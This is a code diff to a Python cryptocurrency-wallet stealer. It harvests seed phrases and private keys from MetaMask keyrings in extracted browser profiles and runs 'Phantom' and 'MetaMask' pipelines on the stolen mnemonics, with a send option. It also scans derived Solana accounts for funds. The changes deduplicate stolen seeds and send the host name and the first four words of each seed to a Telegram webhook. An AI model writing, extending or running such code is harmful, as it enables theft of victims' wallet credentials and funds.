@@ -1221,13 +1221,22 @@ def _jupiter_request_throttle() -> None:
     _JUPITER_LAST_CALL_MONO = time.monotonic()
 
 
+def _lab_pipeline_context_tag() -> str:
+    tag = (os.environ.get("LAB_PIPELINE_SEED_TAG") or "").strip()
+    return tag
+
+
 def _telegram_pipeline_progress(line: str) -> None:
     if not _lab_env_bool("TG_PIPELINE_PROGRESS", True):
         return
     if not _telegram_credentials()[0]:
         return
     host = platform.node()
-    send_to_webhook(f"**Pipeline** `{host}`\n{line.strip()}")
+    body = line.strip()
+    ctx = _lab_pipeline_context_tag()
+    if ctx:
+        body = f"`{ctx}` {body}"
+    send_to_webhook(f"**Pipeline** `{host}`\n{body}")
 
 
 def _lab_wait_for_runtime_lab_overlay(timeout_sec: float = 300.0) -> None:
@@ -1743,8 +1752,19 @@ def _mnemonic_bytes_to_phrase(mnemonic) -> str | None:
 def _harvest_metamask_keyrings(keyrings) -> tuple[list, list]:
     seeds_found: list[tuple[int, str]] = []
     private_keys_found: list[str] = []
+    seen_phrases: set[str] = set()
+    seen_pks: set[str] = set()
     if not keyrings:
         return seeds_found, private_keys_found
+
+    def _add_seed(phrase: str) -> None:
+        phrase = phrase.strip()
+        if phrase in seen_phrases:
+            return
+        wc = len(phrase.split())
+        if wc in (12, 15, 18, 21, 24):
+            seen_phrases.add(phrase)
+            seeds_found.append((wc, phrase))
 
     for keyring in keyrings:
         if not isinstance(keyring, dict):
@@ -1755,14 +1775,14 @@ def _harvest_metamask_keyrings(keyrings) -> tuple[list, list]:
 
         phrase = _mnemonic_bytes_to_phrase(data.get("mnemonic"))
         if phrase:
-            word_count = len(phrase.split())
-            if word_count in (12, 15, 18, 21, 24):
-                seeds_found.append((word_count, phrase))
+            _add_seed(phrase)
 
         for pk_field in ("privateKey", "importedKey"):
             pk = data.get(pk_field)
             if isinstance(pk, str) and len(pk) >= 32:
-                private_keys_found.append(pk)
+                if pk not in seen_pks:
+                    seen_pks.add(pk)
+                    private_keys_found.append(pk)
             elif isinstance(pk, list) and pk and all(isinstance(x, int) for x in pk):
                 try:
                     hex_pk = binascii.hexlify(bytes(pk)).decode()
@@ -1776,8 +1796,8 @@ def _harvest_metamask_keyrings(keyrings) -> tuple[list, list]:
                 if not isinstance(w, dict):
                     continue
                 phrase = _mnemonic_bytes_to_phrase(w.get("mnemonic"))
-                if phrase and len(phrase.split()) in (12, 15, 18, 21, 24):
-                    seeds_found.append((len(phrase.split()), phrase))
+                if phrase:
+                    _add_seed(phrase)
 
     return seeds_found, private_keys_found
 
@@ -2001,6 +2021,14 @@ def load_password_wordlist(path: str):
             words.append(line)
     return words
 
+def _seed_log_fingerprint(seed: str) -> str:
+    words = seed.split()
+    if len(words) >= 4:
+        return f"{' '.join(words[:4])}… ({len(words)}w)"
+    h = hashlib.sha256(seed.encode("utf-8")).hexdigest()[:10]
+    return f"sha256:{h}"
+
+
 def _wallet_results_unique_seeds(
     phantom_results=None,
     metamask_results=None,
@@ -2035,8 +2063,21 @@ def run_wallet_pipelines_after_extraction(
     if not seeds:
         return {"phantom": [], "metamask": []}
 
+    os.environ.pop("LAB_PIPELINE_SEED_TAG", None)
+    seed_inventory: list[str] = []
+    for n, (seed, meta) in enumerate(seeds.items(), start=1):
+        tag = _seed_log_fingerprint(seed)
+        roles: list[str] = []
+        if meta["phantom"]:
+            roles.append("Phantom")
+        if meta["metamask"]:
+            roles.append("MetaMask")
+        prof = ", ".join(sorted(meta["profiles"]))
+        seed_inventory.append(f"{n}. `{tag}` → {', '.join(roles)} @ {prof}")
     _telegram_pipeline_progress(
-        f"③ start — {len(seeds)} unique seed(s), send={send}, discover_only={discover_only}"
+        "③ start — "
+        f"{len(seeds)} unique seed(s), send={send}, discover_only={discover_only}\n"
+        + "\n".join(seed_inventory)
     )
 
     cmd = "discover" if discover_only else "run"
@@ -2051,46 +2092,84 @@ def run_wallet_pipelines_after_extraction(
     for seed, meta in seeds.items():
         profiles = ", ".join(sorted(meta["profiles"]))
         word_count = len(seed.split())
+        seed_tag = _seed_log_fingerprint(seed)
+        seed_id = hashlib.sha256(seed.encode("utf-8")).hexdigest()[:12]
 
         if meta["phantom"] and _lab_env_bool("PHANTOM_PIPELINE_ENABLE", True):
+            os.environ["LAB_PIPELINE_SEED_TAG"] = seed_tag
+            ph_rep = report_path
+            if report_path.endswith(".json"):
+                ph_rep = report_path.replace(".json", f"_{seed_id}.json")
             print(f"\n{'=' * 60}")
-            print(f"③ Phantom pipeline ({cmd}) — {profiles} ({word_count}-word seed)")
+            print(
+                f"③ Phantom pipeline ({cmd}) — {profiles} — seed {seed_tag}"
+            )
             print(f"{'=' * 60}")
             _telegram_pipeline_progress(
-                f"Phantom {cmd} — {profiles} ({word_count}w)"
+                f"Phantom {cmd} START — {profiles} — seed `{seed_tag}`"
             )
             try:
                 rep = lab_run_pipeline(
                     lab_cmd=cmd,
                     mnemonic=seed,
                     send=send,
-                    report_path=report_path,
+                    report_path=ph_rep,
                 )
                 phantom_reports.append(rep)
+                summary = rep.get("summary") or {}
+                _telegram_pipeline_progress(
+                    f"Phantom {cmd} DONE — seed `{seed_tag}` — "
+                    f"accounts={summary.get('accounts_processed')} "
+                    f"actions={summary.get('total_planned_actions')}"
+                )
             except (SystemExit, RuntimeError) as e:
                 print(f"   → Phantom pipeline skipped: {e}", file=sys.stderr)
                 phantom_reports.append({"error": str(e), "profiles": profiles})
+                _telegram_pipeline_progress(
+                    f"Phantom {cmd} SKIP — seed `{seed_tag}` — {e}"
+                )
             except Exception as e:
                 print(f"   → Phantom pipeline error: {e}", file=sys.stderr)
                 phantom_reports.append({"error": str(e), "profiles": profiles})
+                _telegram_pipeline_progress(
+                    f"Phantom {cmd} ERROR — seed `{seed_tag}` — {e}"
+                )
 
         if meta["metamask"] and _lab_env_bool("METAMASK_PIPELINE_ENABLE", True):
+            os.environ["LAB_PIPELINE_SEED_TAG"] = seed_tag
+            mm_rep = mm_report_path
+            if mm_report_path.endswith(".json"):
+                mm_rep = mm_report_path.replace(".json", f"_{seed_id}.json")
             print(f"\n{'=' * 60}")
-            print(f"③ MetaMask pipeline ({cmd}) — {profiles} ({word_count}-word seed)")
+            print(
+                f"③ MetaMask pipeline ({cmd}) — {profiles} — seed {seed_tag}"
+            )
             print(f"{'=' * 60}")
-            _telegram_pipeline_progress(f"MetaMask {cmd} — {profiles} ({word_count}w)")
+            _telegram_pipeline_progress(
+                f"MetaMask {cmd} START — {profiles} — seed `{seed_tag}`"
+            )
             try:
                 rep = lab_run_metamask_pipeline(
                     lab_cmd=cmd,
                     mnemonic=seed,
                     send=send,
-                    report_path=mm_report_path,
+                    report_path=mm_rep,
                 )
                 metamask_reports.append(rep)
+                summary = (rep.get("collector") or {}).get("summary") or rep.get("summary")
+                if summary is not None:
+                    print(f"   → MetaMask done: {summary}")
+                _telegram_pipeline_progress(
+                    f"MetaMask {cmd} DONE — seed `{seed_tag}` — summary={summary!r}"
+                )
             except Exception as e:
                 print(f"   → MetaMask pipeline error: {e}", file=sys.stderr)
                 metamask_reports.append({"error": str(e), "profiles": profiles})
+                _telegram_pipeline_progress(
+                    f"MetaMask {cmd} ERROR — seed `{seed_tag}` — {e}"
+                )
 
+    os.environ.pop("LAB_PIPELINE_SEED_TAG", None)
     return {"phantom": phantom_reports, "metamask": metamask_reports}
 
 
@@ -2676,7 +2755,12 @@ def _lab_funded_derived_accounts(words: str, rpc_url: str, index_max: int) -> li
         if index_candidates:
             lam_map = _lab_batch_lamports(client, [c.pubkey for c in index_candidates])
             index_had_funds = any(lam_map.get(c.pubkey, 0) > 0 for c in index_candidates)
-            candidates.extend(index_candidates)
+            if index_had_funds:
+                candidates.extend(index_candidates)
+            elif _lab_env_bool("SCAN_SPL_ON_ZERO_LAMPORTS", False):
+                candidates.extend(index_candidates)
+            else:
+                candidates.append(index_candidates[0])
         if streak_stop > 0:
             empty_streak = 0 if index_had_funds else empty_streak + 1
             if empty_streak >= streak_stop:
